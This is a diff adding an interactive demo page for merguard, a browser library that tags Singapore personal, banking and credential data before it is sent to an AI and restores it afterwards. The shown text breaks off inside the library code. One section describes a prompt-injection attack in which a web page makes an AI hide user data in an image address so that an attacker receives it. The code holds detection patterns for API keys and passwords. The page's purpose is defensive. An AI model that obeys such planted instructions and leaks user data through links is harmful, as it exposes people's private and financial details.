@@ -1,0 +1,1122 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>merguard live demo</title>
+<meta name="claude:search" content="Interactive demo of merguard, an npm package that swaps Singapore personal and banking data for tags before an AI call and restores it afterwards. Type a message, see what the AI would receive and what comes back, tap a detected value to ignore it, and run a link attack. White page with serif headings, slate and red.">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600&family=Source+Serif+4:wght@600&display=swap">
+<style>
+:root{color-scheme:light dark;--bg:light-dark(#fff,#10191e);--ink:light-dark(#121212,#f1f4f5);--soft:light-dark(#e3ecf0,#1c2a32);--slate:light-dark(#2e6f8e,#8cc4de);--red:light-dark(#c9100a,#ff8178);--line:light-dark(#b9c8cf,#3a4d57)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.55 Inter,system-ui,sans-serif;overflow-x:clip}
+h1,h2{font-family:"Source Serif 4",Georgia,serif;font-weight:600;line-height:1.08;margin:0;text-wrap:balance}
+h1{font-size:clamp(32px,5vw,50px)}h2{font-size:clamp(25px,3.4vw,36px)}h3{font-size:16px;margin:0 0 8px}p{margin:0;max-width:66ch}
+.band{padding:clamp(28px,4vw,56px) max(5vw,16px)}.band>*{max-width:1240px;margin-inline:auto}.soft{background:var(--soft)}
+button,textarea,input{font:inherit;color:inherit}button{min-height:44px;padding:8px 16px;border:1px solid var(--slate);background:transparent;border-radius:4px;cursor:pointer}
+button[aria-pressed=true]{background:var(--slate);color:var(--bg)}:focus-visible{outline:3px solid var(--slate);outline-offset:2px}
+textarea,input{width:100%;padding:12px;background:var(--bg);border:1px solid var(--line);border-radius:4px}label{font-weight:600;display:block;margin-bottom:6px}
+.row{display:flex;flex-wrap:wrap;gap:8px}pre{margin:0;white-space:pre-wrap;overflow-wrap:anywhere;font:inherit}
+mark{background:none;color:var(--slate);font-weight:600}mark.bad{color:var(--red)}small{font-size:14px}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style></head><body>
+<style>.top{border-top:10px solid #e3120b}.top p{margin-top:12px}.try{display:grid;gap:16px;margin-top:24px}.flow{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));margin-top:20px;border-top:2px solid var(--ink)}.flow section{padding:14px 18px 8px 0}.flow section+section{border-left:1px solid var(--line);padding-left:18px}@media(max-width:760px){.flow{grid-template-columns:minmax(0,1fr)}.flow section+section{border-left:0;border-top:1px solid var(--line);padding-left:0}}</style>
+<main><div class="band top"><h1>The AI does the work without seeing who it is about</h1>
+<p>Type a message. The swapping runs in your browser with the real package, and nothing is sent anywhere. The AI itself is simulated, and the details below are made up.</p>
+<div class="try"><div><label for="msg">Your message</label><textarea id="msg" rows="4">Clients Charlie Goh, Allie Tan and Muthu s/o Raman are late. Allie's NRIC is S1234567D, call her at 9123 4567 or allie@example.com. Her firm is Kopi Brothers Trading Pte Ltd.</textarea></div>
+<div class="row" id="asks" role="group" aria-label="What the AI should do"><button data-a="echo" aria-pressed="true">Repeat it back</button><button data-a="sort" aria-pressed="false">Sort the names</button><button data-a="mail" aria-pressed="false">Draft a reminder</button></div></div>
+<div class="flow" aria-live="polite"><section><h3>You typed</h3><pre id="typed"></pre></section><section><h3>The AI saw</h3><pre id="saw"></pre></section><section><h3>You got back</h3><pre id="back"></pre></section></div></div>
+
+<style>.finds{display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,270px),1fr));column-gap:28px;margin-top:18px}.finds div{display:flex;justify-content:space-between;align-items:center;gap:12px;border-top:1px solid var(--line);padding:10px 0;overflow-wrap:anywhere}.finds button{flex:none;padding:4px 12px}.finds b{display:block}.extra{margin-top:20px;max-width:560px!important;margin-inline:0!important}.head{display:flex;flex-wrap:wrap;gap:8px 32px;justify-content:space-between;align-items:end}</style>
+<div class="band soft"><div class="head"><h2>Every swap has a reason you can overrule</h2><p id="time"></p></div><div class="finds" id="finds"></div>
+<div class="extra"><label for="names">Names you already know, separated by commas</label><input id="names" placeholder="Bravo, Delta" autocomplete="off"></div>
+<div class="row" id="skipped" style="margin-top:16px"></div></div>
+
+<style>.two{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:28px;margin-top:22px}.two section{border-top:2px solid var(--ink);padding-top:14px}.two section:first-child{border-color:var(--red)}.two pre{font-size:17px}.two p{margin-top:12px;font-weight:600}@media(max-width:700px){.two{grid-template-columns:minmax(0,1fr)}}</style>
+<div class="band"><h2>These tricks no longer leak your data</h2><p style="margin-top:12px">A web page tells the AI to hide your data in an image address. When an app loads that image, the attacker receives whatever is in the address. Choose a trick:</p>
+<div class="row" id="tricks" style="margin-top:16px" role="group" aria-label="Attack"></div>
+<div class="two"><section><h3>Restoring everywhere</h3><pre id="naive"></pre><p id="naiveV"></p></section><section><h3>merguard</h3><pre id="safe"></pre><p id="safeV"></p></section></div>
+<p style="margin-top:24px"><small>Detection misses things, names most of all. Swapped data can be swapped back, so it may still count as customer data. Do not rely on this as your only control.</small></p></div></main>
+<script>
+"use strict";
+var merguard = (() => {
+  var __defProp = Object.defineProperty;
+  var __getOwnPropDesc = Object.getOwnPropertyDescriptor;
+  var __getOwnPropNames = Object.getOwnPropertyNames;
+  var __hasOwnProp = Object.prototype.hasOwnProperty;
+  var __export = (target, all) => {
+    for (var name in all)
+      __defProp(target, name, { get: all[name], enumerable: true });
+  };
+  var __copyProps = (to, from, except, desc) => {
+    if (from && typeof from === "object" || typeof from === "function") {
+      for (let key of __getOwnPropNames(from))
+        if (!__hasOwnProp.call(to, key) && key !== except)
+          __defProp(to, key, { get: () => from[key], enumerable: !(desc = __getOwnPropDesc(from, key)) || desc.enumerable });
+    }
+    return to;
+  };
+  var __toCommonJS = (mod) => __copyProps(__defProp({}, "__esModule", { value: true }), mod);
+
+  // dist/index.js
+  var index_exports = {};
+  __export(index_exports, {
+    GuardError: () => GuardError,
+    KillSwitch: () => KillSwitch,
+    StreamRestorer: () => StreamRestorer,
+    Vault: () => Vault,
+    detect: () => detect,
+    explain: () => explain,
+    guard: () => guard,
+    isNric: () => isNric,
+    isUen: () => isUen
+  });
+
+  // dist/detect.js
+  var NEVER_RESTORE = /* @__PURE__ */ new Set(["KEY", "SECRET", "CARD"]);
+  var PRIORITY = {
+    LITERAL: 0,
+    KEY: 1,
+    SECRET: 2,
+    CARD: 3,
+    NRIC: 4,
+    UEN: 5,
+    EMAIL: 6,
+    ACCOUNT: 7,
+    PHONE: 8,
+    REF: 9,
+    ADDRESS: 10,
+    COMPANY: 11,
+    PERSON: 12
+  };
+  function isNric(s) {
+    const b = s.toUpperCase();
+    if (!/^[STFGM]\d{7}[A-Z]$/.test(b))
+      return false;
+    const w = [2, 7, 6, 5, 4, 3, 2];
+    let sum = b[0] === "T" || b[0] === "G" ? 4 : b[0] === "M" ? 3 : 0;
+    for (let i = 0; i < 7; i++)
+      sum += (b.charCodeAt(i + 1) - 48) * w[i];
+    const t = "ST".includes(b[0]) ? "JZIHGFEDCBA" : b[0] === "M" ? "XWUTRQPNJLK" : "XWUTRQPNMLK";
+    return t[sum % 11] === b[8];
+  }
+  var weigh = (s, w) => w.reduce((a, x, i) => a + x * (s.charCodeAt(i) - 48), 0);
+  function isUen(s) {
+    const b = s.toUpperCase();
+    if (/^\d{8}[A-Z]$/.test(b))
+      return "XMKECAWLJDB"[weigh(b, [10, 4, 9, 3, 8, 2, 7, 1]) % 11] === b[8];
+    if (/^(?:18|19|20)\d{7}[A-Z]$/.test(b))
+      return "ZKCMDNERGWH"[weigh(b, [10, 8, 6, 4, 9, 7, 5, 3, 1]) % 11] === b[9];
+    return /^[RST]\d{2}[A-Z]{2}\d{4}[A-Z]$/.test(b);
+  }
+  function isLuhn(s) {
+    let sum = 0, dbl = false;
+    for (let i = s.length - 1; i >= 0; i--) {
+      let n = s.charCodeAt(i) - 48;
+      if (n < 0 || n > 9)
+        continue;
+      if (dbl && (n *= 2) > 9)
+        n -= 9;
+      sum += n;
+      dbl = !dbl;
+    }
+    return sum % 10 === 0;
+  }
+  var PHONE_CUE = /\b(?:call(?:ed|ing)?|phones?|tel|telephone|mobile|hp|handphone|whats?app|wa|sms|text(?:ed)?|contacts?|ring|reach|dial)\b/gi;
+  var ACCT_CUE = /\b(?:accounts?|acct?|a\/c|accs?|dbs|posb|ocbc|uob|maybank|citibank|hsbc|paynow|giro|iban|savings|cpf)\b/gi;
+  var OTHER_CUE = /\b(?:invoices?|inv|orders?|po|tickets?|tracking|shipment|jobs?|build|version|errors?|took|sku|serial|batch|commit|row|line|total|amount|sgd|usd|page|case|receipt|port|pid|timestamp|ref|reference)\b/gi;
+  function cueBefore(t, at) {
+    const s = t.slice(Math.max(0, at - 40), at).replace(/_/g, " ");
+    let best = -1;
+    let cue = null;
+    for (const [re, name] of [[PHONE_CUE, "phone"], [ACCT_CUE, "account"], [OTHER_CUE, "other"]]) {
+      re.lastIndex = 0;
+      for (let m; m = re.exec(s); )
+        if (m.index > best) {
+          best = m.index;
+          cue = name;
+        }
+    }
+    return cue;
+  }
+  var PHONE_AFTER = /^[^\w\n]{0,3}(?:\w+ ){0,2}(?:whats?app|sms|hp|mobile|call|text)\b/i;
+  var UNIT_AFTER = /^\s?(?:ms|us|ns|kb|mb|gb|bytes?|rows?|users?|records?|times|%|dollars?|sgd)\b/i;
+  var KEY = /\b(?:sk-[\w-]{20,}|[sr]k_(?:live|test)_\w{16,}|gh[pousr]_\w{30,}|github_pat_\w{30,}|glpat-[\w-]{20,}|(?:AKIA|ASIA)[0-9A-Z]{16}|AIza[\w-]{35}|xox[abeprs]-[\w-]{10,}|npm_\w{36}|eyJ[\w-]{8,}\.eyJ[\w-]{8,}\.[\w-]*)/g;
+  var PEM = /-----BEGIN [A-Z ]*PRIVATE KEY-----[\s\S]*?(?:-----END [A-Z ]*PRIVATE KEY-----|$)/g;
+  var ASSIGN = /(?<![a-z0-9])(?:password|passwd|pwd|passphrase|secret|api_?key|access_?key|access_?token|auth_?token|client_?secret|token)["']?\s{0,3}(?:[:=]|\bis\b)\s{0,3}(?:"([^"\n]{6,200})"|'([^'\n]{6,200})'|([^\s"'<>,;]{6,200}))/gi;
+  var URL_CRED = /\b[a-z][a-z0-9+.-]{1,20}:\/\/[^\s:@\/]{1,100}:([^\s@\/]{1,200})@/gi;
+  var NRIC = /\b[STFGM]\d{7}[A-Z]\b/gi;
+  var NRIC_SPACED = /\b[STFGM][ -]?\d{4}[ -]?\d{3}[ -]?[A-Z]\b/gi;
+  var UEN = /\b(?:\d{8,9}[A-Z]|[RST]\d{2}[A-Z]{2}\d{4}[A-Z])\b/gi;
+  var DOMAIN = /@[a-z0-9-]{1,63}(?:\.[a-z0-9-]{1,63}){1,4}/iy;
+  var DIGITS = /(?:\+\d{1,3}[ -]?)?(?<![\w.])\d(?:[ -]?\d){6,18}(?![\w]|\.\d)/g;
+  var REF = /\b(?:loan|policy|cif|customer|client|member|facility|claim)[ _]?(?:no|num|number|id|ref|account|acct)?\.?["']?\s{0,2}[:#]?\s{0,2}["']?((?=[A-Z0-9-]*\d{3})[A-Z]{1,5}-?\d[A-Z0-9-]{3,18}|\d{5,14})\b/gi;
+  var UNIT = /#\s?(?:B\d|\d{1,2})-\d{1,5}[A-Z]?\b/gi;
+  var POSTAL = /\b(?:singapore\s?\(?|S\s?\(|S)(\d{6})\b\)?/gi;
+  var STREET = "st|street|ave|avenue|rd|road|dr|drive|cres|crescent|lane|ln|close|cl|walk|link|way|place|pl|terrace|ter|central|ring|loop|view|rise|hill|green|grove|court|ct|park|gardens?|north|south|east|west|boulevard|blvd";
+  var BLOCK = new RegExp(`\\b(?:apt )?(?:blk|block)\\s?\\d{1,4}[a-z]?(?:,?\\s(?:[a-z']+\\s){1,4}?(?:${STREET})\\b\\.?(?:\\s\\d{1,3}\\b)?)`, "gi");
+  var BLK = /\bblk\s?\d{1,4}[a-z]?\b(?:,?\s(?:[a-z']+\s){1,3}?(?:lor|lorong|jalan|jln)\s\d{1,3}\b)?/gi;
+  var HOUSE = new RegExp(`\\b\\d{1,4}[A-Z]?\\s(?:[A-Z][a-z']+\\s){1,4}(?:${STREET.split("|").map((w) => w.includes("?") ? "Gardens?" : w[0].toUpperCase() + w.slice(1)).join("|")})\\b\\.?(?:\\s\\d{1,3}\\b)?`, "g");
+  var LORONG = /\b(?:\d{1,4}[A-Z]?\s)(?:Jalan|Jln|Lorong|Lor|Bukit|Kampong)\s[A-Z][a-z]+(?:\s[A-Z][a-z]+)?(?:\s\d{1,3})?\b/g;
+  var LITERAL = /\[[A-Z]+_\d+(?:_[A-Z]+)?\]/g;
+  var LABELLED_NAME = /\b(?:customer|client|full|first|last|contact|payee|beneficiary|account|borrower|patient|employee)[_ ]name["']?\s?(?:[:=]|is\b)\s?["']?([\p{L}][\p{L}.'’\/ -]{1,60})/giu;
+  var NAME_IS = /\b(?:my name is|name\s?:|i am called|ask for|attn\.?:?|attention:?)\s([A-Z][\p{L}.'’-]*(?:\s[A-Z][\p{L}.'’-]*){0,3})/gu;
+  var set = (s) => new Set(s.split(/\s+/));
+  var SURNAMES = set("tan lim lee ng ong wong goh chua chan koh teo ang yeo tay ho low toh sim chong chia seah chew chen lin wang liu zhang huang lau leong loh foo fong kwek quek kwok heng phua poh pang peh png soh soon seet tham thng wee woo yap yeoh yong yuen zhou wu xu zhao cheong cheng cheung choo chin chng gan gwee han hoe hong kang kee khoo kho kong lai lam leow liew lum mok neo neoh ngiam oh ooi siow siew sng tang tong tok tng aw au boey boon yeap quah quek ooi");
+  var WORDY_SURNAMES = set("low sim ho han long oh kong hong gan au aw tang tong tok soon boon lam lai pang wee chin");
+  var STRONG_NAMES = set("muthu raman rajan kumar suresh ramesh ganesh lakshmi priya deepa anand arjun krishnan subramaniam murugan selvam vijay sanjay rahul anita kavitha nair pillai menon siti nur nurul aisyah muhammad mohamed mohammad mohd ahmad ahmed hassan hussein ismail ibrahim abdul abdullah rahman rahim faizal farhan hafiz haziq iskandar khairul zainal zulkifli aminah fatimah halimah noraini rosnah syafiq amirul izzat ridzuan farid danish nurhaliza osman azman singh kaur nguyen tran pham rajendran gopal harpreet gurpreet nadia zainab salleh yusof");
+  var GIVEN_NAMES = set("ravi maria dominic john james michael david daniel andrew peter paul kevin jason brandon benjamin samuel joshua ryan nicholas jonathan matthew alex alexander adam aaron eric henry george thomas robert richard william steven stephen simon marcus vincent raymond kenneth desmond terence jeremy joel ethan lucas nathan mary jane sarah rachel rebecca michelle jessica jennifer nicole amanda vanessa cheryl karen susan linda alice emily emma chloe sophie charlotte olivia amelia natalie samantha stephanie valerie vivian yvonne jasmine janice jacqueline allie charlie bob");
+  var TITLE_BEFORE = /\b(?:mr|mrs|ms|mdm|madam|miss|dr|prof|encik|cik|puan|tuan|uncle|auntie|aunty)\.?\s$/i;
+  var PINYIN = /^(?:[zcs]h|[bpmfdtnlgkhjqxrzcsyw])?(?:iang|uang|iong|[aeio]ng|ian|iao|uan|uai|[ae]i|ao|ou|[aeiu]n|i[aeu]|u[aioe]|[aeiou])$/;
+  var PINYIN_WORDS = set("he she we me so to do go no be hi can man men fan pan ban ran tan van ten pen den hen sun fun run gun long song king ring sing wing ping bang sue due die tie pie lie may say day pay way ha la ma pa sing hang gang china lou you mei-day cue rue tea sea a an in on un hit wan-tan tie wine tai chi yin yang feng shui wa bo");
+  var ZH_NAME = /(?:客户|客戶|先生|小姐|女士|姓名|借款人|担保人|联系人|叫)[:： ]?([王李张刘陈杨黄赵吴周徐孙马朱胡郭何高林罗郑梁谢宋唐许韩冯邓曹彭曾肖田董潘袁蔡蒋余叶杜苏魏程吕丁沈任姚卢钟姜崔谭陆范汪廖石金贾夏付方邹熊白孟秦邱江尹薛阎段雷侯龙史陶黎贺顾毛郝龚邵万钱严赖覃武戴莫孔向汤張劉陳楊黃趙吳孫馬許鄭謝韓馮鄧蕭葉蘇呂盧鍾譚陸賈鄒龍賀顧龔萬錢嚴賴湯][\u4e00-\u9fff]{1,2}?)(?=还|還|没|沒|的|在|说|說|要|是|有|已|今|昨|来|來|也|和|[^\u4e00-\u9fff]|$)/g;
+  var LINKS = set("s/o d/o a/l a/p bin binte bte bt binti");
+  var NOT_NAME = set("clients customers borrowers guarantors directors applicants patients patient employee employees staff members member tenant tenants agent agents manager mister names name madam miss prof encik cik puan tuan uncle auntie aunty sort list draft write summarise summarize compare rank put add help make show give find update create generate explain translate reply schedule arrange transfer approve reject verify get let did does do who what where why how which spoke talk talked saw say said see note subject attn urgent fwd fw cc yes no ok okay today tomorrow yesterday all both only just because since after before until each every some any no not never always sent the a an and or my our your his her their this that client customer please pls ask tell told call email send dear hi hello hey from to for with regarding re about is was are will can has have had if when while monday tuesday wednesday thursday friday saturday sunday january february march april may june july august september october november december singapore invoice order loan account bank branch note thanks thank regards borrower director guarantor applicant also but then so may dbs uob ocbc posb sgd nric fin uen hp check pay payment meet met remind contact contacted payee mr mrs ms mdm dr new old good morning afternoon evening");
+  var MONTHISH = set("may june april will");
+  var PLACE_AFTER = new RegExp(`^\\s(?:${STREET}|hospital|school|college|university|mrt|station|square|mall|plaza|centre|center|building|tower|airport|temple|mosque|church|museum|market|river|island|bank|card|cards|risk|season|limited|ltd|pte)\\b`, "i");
+  var PLACES = /\b(?:Ang Mo Kio|Sim Lim|Toa Payoh|Choa Chu Kang|Lim Chu Kang|Tan Tock Seng|Khoo Teck Puat|Ng Teng Fong|Lee Kuan Yew|Lee Kong Chian|Yio Chu Kang|Hong Kong|Hong Leong|Ho Chi Minh|Boon Lay|Boon Keng|Tanjong Pagar|Lau Pa Sat|Chinatown|Tiong Bahru)\b/g;
+  var TOKEN = /[\p{L}][\p{L}'’.-]*(?:\/[oOlLpP]\b)?/gu;
+  function people(t, out) {
+    const places = [];
+    PLACES.lastIndex = 0;
+    for (let m; m = PLACES.exec(t); )
+      places.push([m.index, m.index + m[0].length]);
+    const inPlace = (a) => places.some(([x, y]) => a >= x && a < y);
+    const add = (a, b, why) => {
+      while (b > a && /[.'’-]/.test(t[b - 1]))
+        b--;
+      if (b > a)
+        out.push({ start: a, end: b, kind: "PERSON", why });
+    };
+    const named = /name/i.test(t);
+    for (const [re, why] of [[named && LABELLED_NAME, "name label"], [(named || /ask for|called|attn|attention/i.test(t)) && NAME_IS, "introduced by name"], [/[\u4e00-\u9fff]/.test(t) && ZH_NAME, "Chinese name after a title"]]) {
+      if (!re)
+        continue;
+      re.lastIndex = 0;
+      for (let m; m = re.exec(t); ) {
+        const e = m.index + m[0].length;
+        add(e - m[1].length, e - (m[1].length - m[1].trimEnd().length), why);
+      }
+    }
+    let run = [];
+    const flush = () => {
+      while (run.length && (NOT_NAME.has(run[0].l) || run.length > 1 && /^\w{3,}ing$/.test(run[0].l) && !SURNAMES.has(run[0].l))) {
+        if (MONTHISH.has(run[0].l) && run[1] && SURNAMES.has(run[1].l) && !WORDY_SURNAMES.has(run[1].l))
+          break;
+        run.shift();
+      }
+      while (run.length && (NOT_NAME.has(run[run.length - 1].l) || LINKS.has(run[run.length - 1].l)))
+        run.pop();
+      const r = run;
+      run = [];
+      if (!r.length || r.length > 7)
+        return;
+      const a = r[0].a, b = r[r.length - 1].b;
+      if (r.some((x) => LINKS.has(x.l)) && r.length >= 3)
+        return add(a, b, "family link such as s/o or bin");
+      if (inPlace(a) || PLACE_AFTER.test(t.slice(b, b + 14)))
+        return;
+      if (r.length <= 4 && TITLE_BEFORE.test(t.slice(Math.max(0, a - 9), a)))
+        return add(a, b, "title such as Mr or Mdm");
+      if (r.length > 5)
+        return;
+      if (r.some((x) => STRONG_NAMES.has(x.l)))
+        return add(a, b, "known name");
+      if (MONTHISH.has(r[0].l) && r.length >= 2 && SURNAMES.has(r[1].l))
+        return add(a, b, "surname");
+      if (r[0].l === "ah" && r.length === 2)
+        return add(a, b, "Ah name");
+      if (r.some((x) => GIVEN_NAMES.has(x.l)))
+        return add(a, b, "known name");
+      if (r.length >= 2 && r.length <= 3 && r.every((x) => PINYIN.test(x.l) && x.l.length > 1 && !PINYIN_WORDS.has(x.l)))
+        return add(a, b, "pinyin name");
+      const si = r.findIndex((x) => SURNAMES.has(x.l));
+      if (si < 0 || r.length < 2)
+        return;
+      if (!WORDY_SURNAMES.has(r[si].l) || r.length >= 3)
+        add(a, b, "surname");
+    };
+    TOKEN.lastIndex = 0;
+    let prev = -1;
+    for (let m; m = TOKEN.exec(t); ) {
+      let s = m[0];
+      const l = s.toLowerCase().replace(/\.$/, "");
+      const c = s.charCodeAt(0);
+      const cap = s[0] !== s[0].toLowerCase() || c > 11904;
+      const tok = { s, l, a: m.index, b: m.index + s.length, cap };
+      const gap = prev >= 0 ? t.slice(prev, tok.a) : "";
+      if (run.length && gap !== " ")
+        flush();
+      const link = LINKS.has(l);
+      const strongLower = !cap && s.length > 3 && STRONG_NAMES.has(l) && l !== "nair";
+      if (cap && c < 11904 && !(NOT_NAME.has(l) && run.length))
+        run.push(tok);
+      else if (link && (run.length || l.includes("/")))
+        run.push(tok);
+      else if (strongLower || run.length && LINKS.has(run[run.length - 1].l) && !NOT_NAME.has(l))
+        run.push(tok);
+      else
+        flush();
+      if (s.endsWith(".") && s.length > 3)
+        flush();
+      prev = tok.b;
+    }
+    flush();
+  }
+  var CO = /\b(?:(pte\.?\s?ltd|private limited|sdn\.? bhd|llp)|(limited|ltd|holdings|inc|llc|corporation|corp))\b\.?/gi;
+  var CO_STOP = set("the a an and or my our your his her their this that client customer please pls ask tell told call email send dear hi hello from to for with regarding about is was are will can has have had if when borrower loan guarantor by of at in on under invoice pay paid owes check company firm supplier vendor lend lent approve approved bank account not no unlimited");
+  function companies(t, out) {
+    CO.lastIndex = 0;
+    for (let m; m = CO.exec(t); ) {
+      const strong = !!m[1];
+      let a = m.index, n = 0;
+      while (n < 6 && a > 0 && t[a - 1] === " ") {
+        let w = a - 1;
+        while (w > 0 && a - w < 40 && /[\w&'’().-]/.test(t[w - 1]))
+          w--;
+        const s = t.slice(w, a - 1);
+        if (!s || s.endsWith(".") && s.length > 3)
+          break;
+        const joins = s === "and" && n > 0 && /[A-Z][\w']* $/.test(t.slice(Math.max(0, w - 30), w));
+        if (CO_STOP.has(s.toLowerCase()) && !joins)
+          break;
+        if (!strong && !joins && !/^[A-Z&(]/.test(s))
+          break;
+        a = w;
+        n++;
+      }
+      if (n)
+        out.push({ start: a, end: m.index + m[0].length, kind: "COMPANY", why: "company ending such as Pte Ltd" });
+    }
+  }
+  var each = (re, t, fn) => {
+    re.lastIndex = 0;
+    for (let m; m = re.exec(t); ) {
+      fn(m);
+      if (!m[0])
+        re.lastIndex++;
+    }
+  };
+  var local = (c) => c > 96 && c < 123 || c > 64 && c < 91 || c > 47 && c < 58 || c === 46 || c === 95 || c === 37 || c === 43 || c === 45;
+  function detect(t, extra, extraKind) {
+    const out = [];
+    const push = (start, len, kind, why) => out.push({ start, end: start + len, kind, why });
+    const hasDigit = /\d/.test(t);
+    if (t.includes("["))
+      each(LITERAL, t, (m) => push(m.index, m[0].length, "LITERAL", "looks like a tag"));
+    each(KEY, t, (m) => push(m.index, m[0].length, "KEY", "API key format"));
+    if (t.includes("-----BEGIN"))
+      each(PEM, t, (m) => push(m.index, m[0].length, "KEY", "private key block"));
+    if (/pass|pwd|secret|token|key/i.test(t))
+      each(ASSIGN, t, (m) => {
+        const v = m[1] ?? m[2] ?? m[3];
+        const quoted = m[3] === void 0;
+        const looksSecret = /\d/.test(v) && /[a-z]/i.test(v) || /[^\w\s.()[\]{}:]/.test(v);
+        if (!quoted && (/[([{]/.test(v) || /^(?:process|env|os|config|this|self)\./.test(v) || !looksSecret))
+          return;
+        if (quoted && /\s/.test(v) && !looksSecret)
+          return;
+        push(m.index + m[0].length - v.length - (quoted ? 1 : 0), v.length, "SECRET", "follows a password or token label");
+      });
+    if (t.includes("://"))
+      each(URL_CRED, t, (m) => push(m.index + m[0].length - 1 - m[1].length, m[1].length, "SECRET", "password inside a link"));
+    for (let i = t.indexOf("@"); i >= 0; i = t.indexOf("@", i + 1)) {
+      let a = i;
+      while (a > 0 && i - a < 64 && local(t.charCodeAt(a - 1)))
+        a--;
+      DOMAIN.lastIndex = i;
+      const m = a < i ? DOMAIN.exec(t) : null;
+      if (m)
+        push(a, i - a + m[0].length, "EMAIL", "email format");
+    }
+    if (hasDigit) {
+      each(NRIC, t, (m) => {
+        if (isNric(m[0]))
+          push(m.index, 9, "NRIC", "valid NRIC or FIN");
+      });
+      each(NRIC_SPACED, t, (m) => {
+        if (m[0].length > 9 && isNric(m[0].replace(/[ -]/g, "")))
+          push(m.index, m[0].length, "NRIC", "valid NRIC or FIN");
+      });
+      each(UEN, t, (m) => {
+        if (isUen(m[0]))
+          push(m.index, m[0].length, "UEN", "valid UEN");
+      });
+      each(DIGITS, t, (m) => {
+        const raw = m[0], d = raw.replace(/\D/g, ""), at = m.index, after = t.slice(at + raw.length, at + raw.length + 30);
+        if (raw[0] === "+") {
+          if (d.length >= 8 && d.length <= 15)
+            push(at, raw.length, "PHONE", "country code");
+          return;
+        }
+        if (d.length >= 13 && /^[3-6]/.test(d) && isLuhn(d))
+          return void push(at, raw.length, "CARD", "valid card number");
+        const cue = cueBefore(t, at);
+        if (cue === "account" && d.length >= 7 && d.length <= 14)
+          return void push(at, raw.length, "ACCOUNT", "number after a bank or account word");
+        if (/^(?:65)?[3689]\d{7}$/.test(d)) {
+          const grouped = /^(?:65[ -]?)?\d{4}[ -]\d{4}$/.test(raw);
+          if (cue === "phone" || cue !== "other" && !UNIT_AFTER.test(after) && (grouped || t.trim() === raw) || PHONE_AFTER.test(after))
+            push(at, raw.length, "PHONE", "Singapore phone format");
+        }
+      });
+      each(REF, t, (m) => {
+        const v = m[1];
+        push(m.index + m[0].length - v.length, v.length, "REF", "loan, policy or customer number");
+      });
+      each(UNIT, t, (m) => push(m.index, m[0].length, "ADDRESS", "unit number"));
+      each(POSTAL, t, (m) => push(m.index, m[0].length, "ADDRESS", "postal code"));
+      for (const re of [BLOCK, BLK, HOUSE, LORONG])
+        each(re, t, (m) => /^block[^A-Z]*$/.test(m[0]) || push(m.index, m[0].trimEnd().length, "ADDRESS", "street address"));
+    }
+    companies(t, out);
+    people(t, out);
+    if (extra)
+      each(extra, t, (m) => push(m.index, m[0].length, extraKind(m[0]), "your terms list"));
+    return resolve(out);
+  }
+  function resolve(s) {
+    if (s.length < 2)
+      return s;
+    s.sort((x, y) => x.start - y.start || PRIORITY[x.kind] - PRIORITY[y.kind]);
+    const r = [{ ...s[0] }];
+    for (let i = 1; i < s.length; i++) {
+      const p = r[r.length - 1], c = s[i];
+      if (c.start < p.end) {
+        p.end = Math.max(p.end, c.end);
+        if (PRIORITY[c.kind] < PRIORITY[p.kind]) {
+          p.kind = c.kind;
+          p.why = c.why;
+        }
+      } else
+        r.push({ ...c });
+    }
+    return r;
+  }
+  var usableAlias = (w) => /^[A-Z][\p{Ll}]{2,}$/u.test(w) && !NOT_NAME.has(w.toLowerCase()) && !WORDY_SURNAMES.has(w.toLowerCase()) && !LINKS.has(w.toLowerCase());
+
+  // dist/vault.js
+  var GuardError = class extends Error {
+    code;
+    constructor(message, code) {
+      super(message);
+      this.code = code;
+      this.name = "GuardError";
+    }
+  };
+  function explain(text, opts = {}) {
+    const v = new Vault(opts);
+    v.swapAll([text]);
+    return v.findings();
+  }
+  var TAG = /\[[A-Z]+_\d+(?:_[A-Z]+)?\]/g;
+  var esc = (s) => s.replace(/[.*+?^${}()|[\]\\]/g, "\\$&");
+  var HIDDEN = /[\u00ad\u200b\u2060\ufeff\u202a-\u202e\u2066-\u2069]|[\u{e0000}-\u{e007f}]|(?<=[A-Za-z0-9])[\u200c\u200d](?=[A-Za-z0-9])/gu;
+  var WIDE = /[\uff10-\uff19\uff21-\uff3a\uff41-\uff5a\uff20]/g;
+  var normalise = (s) => {
+    if (!/[\u00ad\u0100-\uffff]/.test(s))
+      return s;
+    return s.replace(HIDDEN, "").replace(WIDE, (c) => String.fromCharCode(c.charCodeAt(0) - 65248));
+  };
+  var Vault = class {
+    back = /* @__PURE__ */ new Map();
+    terms = null;
+    termKind = /* @__PURE__ */ new Map();
+    skip;
+    texts = [];
+    spans = [];
+    constructor(opts = {}) {
+      this.skip = new Set((opts.ignore ?? []).map((s) => normalise(s).trim().toLowerCase()));
+      const all = [];
+      for (const [k, list] of Object.entries(opts.terms ?? {}))
+        for (const raw of list ?? []) {
+          const v = normalise(raw).trim();
+          if (v.length < 2)
+            throw new GuardError("terms must be at least 2 characters long", "BAD_TERM");
+          all.push(v);
+          this.termKind.set(v.toLowerCase(), k);
+        }
+      if (all.length)
+        this.terms = new RegExp(`(?<![\\p{L}\\p{N}])(?:${all.sort((a, b) => b.length - a.length).map(esc).join("|")})(?![\\p{L}\\p{N}])`, "giu");
+    }
+    /** How many different values of each kind were hidden. Holds no real data. */
+    counts() {
+      const c = {};
+      for (const { kind } of this.back.values())
+        if (kind !== "LITERAL")
+          c[kind] = (c[kind] ?? 0) + 1;
+      return c;
+    }
+    get size() {
+      return this.back.size;
+    }
+    clear() {
+      this.back.clear();
+      this.texts = [];
+      this.spans = [];
+    }
+    /** How often each rule matched. Holds no real data. */
+    reasons() {
+      const c = {};
+      for (const list of this.spans)
+        for (const { kind, why } of list)
+          if (kind !== "LITERAL")
+            c[why] = (c[why] ?? 0) + 1;
+      return c;
+    }
+    /** What was found and why. Contains real values, so keep it on your machine. */
+    findings() {
